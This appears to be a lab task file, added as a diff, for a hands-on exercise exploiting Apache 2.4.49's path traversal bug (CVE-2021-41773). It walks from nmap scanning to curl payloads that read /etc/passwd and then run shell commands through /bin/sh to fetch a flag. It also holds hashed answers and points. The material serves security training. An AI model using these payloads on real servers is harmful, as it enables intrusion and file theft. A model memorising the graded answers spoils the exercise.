@@ -1,0 +1,116 @@
+{
+  "objective": "A web server on {network} runs Apache 2.4.49. Use the path traversal bug (CVE-2021-41773) to read a file outside the web root, then run a command through it and read the flag in /var/www.",
+  "intro": "You work from your Kali box ({kali_ip}). Open a terminal on its desktop. One target is on the same private network and serves web pages. Only attack the target in this lab.",
+  "machines": [
+    {
+      "id": "kali",
+      "role": "attacker",
+      "template": "practice-kali"
+    },
+    {
+      "id": "target",
+      "role": "target",
+      "template": "practice-target"
+    }
+  ],
+  "setup": [
+    {
+      "machine": "target",
+      "do": "flag",
+      "id": "web-flag",
+      "path": "/var/www/flag.txt",
+      "owner": "www-data"
+    }
+  ],
+  "tasks": [
+    {
+      "id": "find-the-port",
+      "title": "Find the web server",
+      "goal": "Find which TCP port on {target_ip} is open and serving web pages.",
+      "tool": "Use nmap with a TCP connect scan.",
+      "do": "nmap -sT {target_ip}",
+      "expect": "A table with PORT, STATE and SERVICE, and one open row with http in the SERVICE column.",
+      "hint": "Look for the row whose STATE is open. Web servers usually listen on port 80.",
+      "frameworks": [
+        "attack:T1046"
+      ],
+      "questions": [
+        {
+          "id": "port",
+          "ask": "Which TCP port is open? (just the number)",
+          "answer_sha256": [
+            "48449a14a4ff7d79bb7a1b6f3d488eba397c36ef25634c111b49baf362511afc",
+            "de242b472183de97ec1fde7458fa5c64d2a1288383a5c5d6a93e22529bd544e3"
+          ],
+          "points": 5
+        }
+      ]
+    },
+    {
+      "id": "name-the-version",
+      "title": "Read the version",
+      "goal": "Find out which web server software and version answers on that port.",
+      "tool": "Use nmap's version detection on the open port.",
+      "do": "nmap -sV -p 80 {target_ip}",
+      "expect": "The row now has a VERSION column naming the server and its version number.",
+      "hint": "The VERSION column names the software (Apache httpd) and the exact version. Old versions have known bugs.",
+      "frameworks": [
+        "attack:T1046"
+      ],
+      "questions": [
+        {
+          "id": "version",
+          "ask": "What is the Apache version number? (like 2.4.49)",
+          "answer_sha256": [
+            "614c02edc6077ec325338ed6b15d69f273ec4cbb2345a898f7d110943ebb7fd3",
+            "1ce32d7fc29810c4933bdeeef0fbed69194509d878b7c8624eada9a8ccd50efb",
+            "3ee077be1cfb726bf510f88e39bbaca17a549e1c8e1d71a5857404a280fb9d99"
+          ],
+          "points": 10
+        }
+      ]
+    },
+    {
+      "id": "walk-out",
+      "title": "Walk out of the web root",
+      "goal": "Use the path traversal bug to read /etc/passwd, a file that lives outside the web root.",
+      "tool": "Use curl with --path-as-is so it does not tidy up the ../ in the path.",
+      "do": "curl -s --path-as-is \"http://{target_ip}/cgi-bin/.%2e/.%2e/.%2e/.%2e/etc/passwd\"",
+      "expect": "The contents of /etc/passwd: many lines of name:x:number:number:...:/path/to/shell .",
+      "hint": "Each line of /etc/passwd ends with that account's login shell. Find the line that starts with root: and read its last field.",
+      "frameworks": [
+        "attack:T1190"
+      ],
+      "questions": [
+        {
+          "id": "root-shell",
+          "ask": "What login shell is listed for root? (the full path, like /bin/bash)",
+          "answer_sha256": [
+            "b1fd29aea4dad2af84fad34e1f3c7fc8e2b7844731f14944381baeb581c333b6"
+          ],
+          "points": 15
+        }
+      ]
+    },
+    {
+      "id": "run-a-command",
+      "title": "Turn reading into running",
+      "goal": "Use the same bug against /cgi-bin to run a command on the target and read the flag in /var/www/flag.txt.",
+      "tool": "Use curl again, but POST a command to /bin/sh through the cgi path.",
+      "do": "curl -s --path-as-is --data \"echo Content-Type: text/plain; echo; cat /var/www/flag.txt\" \"http://{target_ip}/cgi-bin/.%2e/.%2e/.%2e/.%2e/bin/sh\"",
+      "expect": "After a blank line, the command's output: a line that looks like DW{{...}}.",
+      "hint": "Because cgi is turned on, the traversal can reach /bin/sh and run what you send with --data. The flag file is at /var/www/flag.txt and the web user can read it.",
+      "frameworks": [
+        "attack:T1059.004"
+      ],
+      "questions": [
+        {
+          "id": "flag",
+          "ask": "What is in /var/www/flag.txt?",
+          "flag": "web-flag",
+          "points": 20
+        }
+      ]
+    }
+  ]
+}
